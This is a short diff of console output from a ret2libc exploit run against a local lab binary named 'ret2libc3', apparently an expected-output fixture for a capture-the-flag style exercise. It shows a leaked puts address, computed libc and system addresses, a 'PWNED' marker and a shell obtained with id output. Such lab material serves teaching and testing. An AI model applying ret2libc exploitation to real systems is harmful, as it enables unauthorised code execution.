@@ -15,8 +15,10 @@
     SHSTK:      Enabled
     IBT:        Enabled
 [x] Starting local process './ret2libc3'
-[+] Starting local process './ret2libc3': pid 2319
-[*] puts @ 0xf7d72810
-[+] libc base = 0xf7d00000, system = 0xf7d47cd0
+[+] Starting local process './ret2libc3': pid 3001
+[*] puts @ 0xf7d22810
+[+] libc base = 0xf7cb0000, system = 0xf7cf7cd0
+RET2LIBC3_PWNED
+uid=1234(user) gid=1234(user) groups=1234(user)
 [+] ret2libc3: shell obtained!
-[*] Process './ret2libc3' stopped with exit code -11 (SIGSEGV) (pid 2319)
+[*] Process './ret2libc3' stopped with exit code -11 (SIGSEGV) (pid 3001)
